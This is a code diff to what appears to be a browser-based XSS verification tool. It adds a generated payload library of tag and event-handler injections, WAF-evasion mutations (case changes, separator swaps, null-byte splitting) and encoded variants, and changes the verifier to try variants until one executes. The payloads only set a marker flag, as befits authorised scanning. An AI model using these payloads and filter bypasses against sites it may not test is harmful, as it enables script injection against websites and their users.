@@ -112,7 +112,7 @@ function markerProbe(marker) {
  */
 export function contextFixtures(marker) {
   const flag = `window.__xssExec=(window.__xssExec||[]);window.__xssExec.push('${marker}')`;
-  return [
+  const base = [
     { context: 'html', probe: execProbe(marker) },
     { context: 'script-string-double', probe: `";${flag};//` },
     { context: 'script-string-single', probe: `';${flag};//` },
@@ -128,6 +128,57 @@ export function contextFixtures(marker) {
     { context: 'textarea-breakout', probe: `</textarea><svg onload="${flag}">` },
     { context: 'title-breakout', probe: `</title><svg onload="${flag}">` },
   ];
+
+  // Generated payload library: tag x event x mutation (flag-only execution)
+  const generated = [];
+  const tagEvents = [
+    ['svg', 'onload'], ['img src=x', 'onerror'], ['body', 'onload'],
+    ['input autofocus', 'onfocus'], ['select autofocus', 'onfocus'],
+    ['textarea autofocus', 'onfocus'], ['video><source src=x', 'onerror'],
+    ['audio src=x', 'onerror'], ['details open', 'ontoggle'],
+    ['marquee', 'onstart'], ['iframe srcdoc="<svg onload=FLAG>"', ''],
+    ['object data="data:text/html,<svg onload=FLAG>"', ''],
+    ['embed src="data:text/html,<svg onload=FLAG>"', ''],
+    ['form><button formaction="javascript:FLAG"', ''],
+    ['math><mi//xlink:href="data:x,<script>FLAG</script>"', ''],
+    ['isindex formaction="javascript:FLAG"', ''],
+    ['keygen autofocus', 'onfocus'], ['a href="javascript:FLAG"', ''],
+  ];
+  for (const [tag, event] of tagEvents) {
+    const probe = event
+      ? `<${tag} ${event}="${flag}">`
+      : `<${tag.replaceAll('FLAG', flag)}>`;
+    generated.push({ context: `tag-${tag.split(/[ >]/)[0]}`, probe, click: tag.startsWith('a ') });
+  }
+  // WAF mutations of the core vectors
+  const cores = [
+    `<svg onload="${flag}">`, `<img src=x onerror="${flag}">`,
+    `<details open ontoggle="${flag}">`, `<script>${flag}</script>`,
+  ];
+  const mutations = [
+    (s) => s.replace(/<(\w+)/g, (m, g) => '<' + g.toUpperCase()),
+    (s) => s.replace(/ /g, '/'),
+    (s) => s.replace(/ /g, '\t'),
+    (s) => s.replace(/"/g, "'"),
+    (s) => s.replace(/"/g, '`'),
+    (s) => s.replace(/on(\w+)=/g, 'on$1 ='),
+    (s) => s.replace(/<(\w+)/, '<$1\n'),
+    (s) => s.replace(/<svg/, '<svg><svg'),
+    (s) => s.replace(/alert|onerror|onload/g, (m) => m.split('').join('\u0000')),
+  ];
+  cores.forEach((core, ci) => mutations.forEach((mut, mi) => {
+    generated.push({ context: `waf-mutation-${ci}-${mi}`, probe: mut(core) });
+  }));
+  // Encoding variants
+  const encBase = `<svg onload="${flag}">`;
+  generated.push(
+    { context: 'enc-url', probe: encodeURIComponent(encBase) },
+    { context: 'enc-double-url', probe: encodeURIComponent(encodeURIComponent(encBase)) },
+    { context: 'enc-html-entity', probe: encBase.replace(/</g, '&lt;').replace(/>/g, '&gt;') },
+    { context: 'enc-unicode', probe: encBase.replace(/</g, '\\u003c').replace(/>/g, '\\u003e') },
+    { context: 'enc-utf7', probe: '+ADw-svg onload=+ACIA-' + flag + '+ACIA-+AD4-' },
+  );
+  return [...base, ...generated];
 }
 
 function execProbe(marker) {
@@ -333,7 +384,7 @@ export class BrowserVerifier {
           const fx = await this.openPage(context);
           try {
             await fx.page.goto(fxUrl.href, { waitUntil: 'load' }).catch(() => {});
-            await fx.page.waitForTimeout(180);
+            await fx.page.waitForTimeout(120);
             if (fixture.click) {
               await fx.page.evaluate(() => {
                 for (const a of document.querySelectorAll('a[href^="javascript:"]')) a.click();
@@ -343,9 +394,10 @@ export class BrowserVerifier {
             const obs = await observePage(fx.page, execMarker);
             const candidate = { fixture, obs, url: fxUrl.href, capture: fx.capture, page: fx.page };
             if (obs.executed) { best = candidate; break; }
-            if (obs.elementParsed) {
+            if (obs.elementParsed && !best?.obs.elementParsed) {
               if (best) await best.page.close().catch(() => {});
-              best = candidate; break;
+              best = candidate; // keep trying WAF variants until execution or library exhausted
+              continue;
             }
             if (!best || (obs.elementParsed && !best.obs.elementParsed)) {
               if (best) await best.page.close().catch(() => {});
